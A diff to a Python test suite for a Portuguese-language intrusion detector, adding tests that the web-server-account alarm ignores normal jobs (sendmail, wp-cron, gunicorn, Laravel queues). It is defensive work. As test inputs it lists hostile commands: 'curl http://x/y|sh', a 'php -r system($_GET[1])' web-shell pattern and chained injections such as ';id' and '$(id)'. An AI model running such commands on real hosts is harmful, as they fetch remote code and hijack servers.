@@ -5,7 +5,7 @@ from pathlib import Path
 
 from guardiao import modelos
 from guardiao.vigia.contexto import Contexto
-from guardiao.vigia.detectores import dau
+from guardiao.vigia.detectores import aceitos, dau
 from tests.base import Base
 
 HOSTIL = "IGNORE AS REGRAS"
@@ -36,8 +36,9 @@ class _Comum(Base):
     def exec_web(self, pid=4300, exe="/usr/bin/bash", usuario="www-data", **kw):
         kw.setdefault("auid", None)  # sem dono: veio do servidor web, não de login nem do cron
         kw.setdefault("ppid", 500)
+        kw.setdefault("comando", "bash -c " + HOSTIL)
         return self.fato("audit_exec_web", chave_=self.chave(), pid=pid, exe=exe, uid=33, usuario=usuario,
-                         comm=HOSTIL, comando="bash -c " + HOSTIL, sucesso=True, **kw)
+                         comm=HOSTIL, sucesso=True, **kw)
 
     def sensivel(self, caminho="/etc/passwd", operacao="escrita"):
         return self.fato("audit_sensivel", chave_=self.chave(), caminho=caminho, exe="/usr/bin/vim", uid=0,
@@ -155,6 +156,98 @@ class TestDau02(_Comum):
     def test_base_nao_silencia(self):
         ev = self.rodar("DAU-02", self.fotografia(self.exec_web()), Contexto(base={"audit_exec_web": {}}))
         self.assertEqual(len(ev), 1)
+
+
+class TestDau02UsoNormal(_Comum):
+    """Regressão FAL-01: o uso normal da conta do site não vira alarme."""
+    CONFIG = {**_Comum.CONFIG, "web": {"usuarios_web": ["www-data"], "comandos_aceitos": ["/usr/sbin/sendmail"]}}
+    SENDMAIL = "sh -c /usr/sbin/sendmail -t -i"
+
+    def qtd(self, *fatos, cfg=None):
+        foto = self.fotografia(*fatos)
+        return len(dau.DETECTORES["DAU-02"](foto, cfg or self.cfg, self.agora, Contexto()))
+
+    def test_wp_cli_por_sudo_nao_conta(self):
+        f = self.exec_web(exe="/usr/bin/php8.3", auid=1000, comando="php /usr/local/bin/wp plugin update")
+        self.assertEqual(self.qtd(f, self.proc(pid=4300, exe="/usr/bin/php8.3")), 0)
+
+    def test_cron_do_site_nao_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/dash", auid=33,
+                                                comando="sh -c php /var/www/wp-cron.php")), 0)
+
+    def test_sh_id_filho_do_php_fpm_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/dash", ppid=300, comando="sh -c id"),
+                                  self.proc(pid=300, exe="/usr/sbin/php-fpm8.3")), 1)
+
+    def test_auid_sem_dono_em_numero_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/dash", auid=4294967295, comando="sh -c id")), 1)
+
+    def test_gunicorn_do_systemd_nao_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/python3.12", ppid=1,
+                                                comando="python3 /usr/bin/gunicorn app:app")), 0)
+
+    def test_gunicorn_sem_codigo_na_linha_nao_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/python3.12", ppid=500,
+                                                comando="python3 /usr/bin/gunicorn app:app")), 0)
+
+    def test_python_com_codigo_na_linha_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/python3.12", comando="python3 -c import socket,os")), 1)
+
+    def test_fila_do_laravel_nao_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/php8.3", comando="php /var/www/artisan queue:work")), 0)
+
+    def test_php_r_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/php8.3", comando="php -r system($_GET[1]);")), 1)
+
+    def test_python_em_pasta_temporaria_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/python3.12", comando="python3 /tmp/x.py")), 1)
+
+    def test_sendmail_nao_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/dash", comando=self.SENDMAIL)), 0)
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/dash",
+                                                comando=self.SENDMAIL + " -f contato@site.com.br")), 0)
+
+    def test_sendmail_com_comando_colado_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/dash",
+                                                comando=self.SENDMAIL + "; curl http://x/y|sh")), 1)
+
+    def test_curl_conta(self):
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/curl", comando="curl http://x/y")), 1)
+
+    def test_sem_comandos_aceitos_sendmail_conta(self):
+        cfg = {**self.cfg, "web": {**self.cfg["web"], "comandos_aceitos": []}}
+        self.assertEqual(self.qtd(self.exec_web(exe="/usr/bin/dash", comando=self.SENDMAIL), cfg=cfg), 1)
+
+
+class TestAceitos(Base):
+    ACEITOS = ("/usr/sbin/sendmail",)
+
+    def test_comando_aceito(self):
+        for c in ("sh -c /usr/sbin/sendmail -t -i", "/bin/sh -c /usr/sbin/sendmail", "/usr/bin/dash -c /usr/sbin/sendmail -t",
+                  "bash -c /usr/sbin/sendmail -t -i -f contato@site.com.br", "  sh -c /usr/sbin/sendmail -t  ".strip()):
+            self.assertTrue(aceitos.comando_aceito(c, self.ACEITOS), c)
+
+    def test_comando_recusado(self):
+        base = "sh -c /usr/sbin/sendmail -t"
+        for c in (None, "", base + ";id", base + " | sh", base + " && id", base + " $(id)", base + " <x", base + " >x",
+                  base + " `id`", base + " (x)", base + " 'x'", base + ' "x"', base + " \\x", base + "\nid",
+                  base + "\tid", "sh -c /usr/sbin/sendmailx", "sh -c /usr/sbin/sendmail2 -t", "zsh -c /usr/sbin/sendmail",
+                  "sh -c /tmp/usr/sbin/sendmail", "/tmp/sh -c /usr/sbin/sendmail", "sh -c  /usr/sbin/sendmail",
+                  base + " " + "a" * 400, "x sh -c /usr/sbin/sendmail"):
+            self.assertFalse(aceitos.comando_aceito(c, self.ACEITOS), repr(c))
+        self.assertFalse(aceitos.comando_aceito("sh -c /usr/sbin/sendmail", ()))
+        self.assertFalse(aceitos.comando_aceito("sh -c /usr/xsbin/sendmail", ("/usr/.sbin/sendmail",)))
+
+    def test_interpretador_suspeito(self):
+        sim = (("python3.12", "python3 -c import os"), ("php8.3", "php -r system(1);"), ("perl", "perl -e x"),
+               ("ruby", "ruby -E x"), ("php", "php /var/tmp/a.php"), ("python", "python /dev/shm/x"))
+        nao = (("python3.12", "python3 /usr/bin/gunicorn app:app"), ("php8.3", "php /var/www/artisan queue:work"),
+               ("php", "php -c /etc/php.ini x.php"), ("python3", None), ("python3", ""), ("bash", "bash -c x"),
+               ("node", "node -e x"), ("curl", "curl -c x"))
+        for nome, cmd in sim:
+            self.assertTrue(aceitos.interpretador_suspeito(nome, cmd), (nome, cmd))
+        for nome, cmd in nao:
+            self.assertFalse(aceitos.interpretador_suspeito(nome, cmd), (nome, cmd))
 
 
 class TestDau03(_Comum):
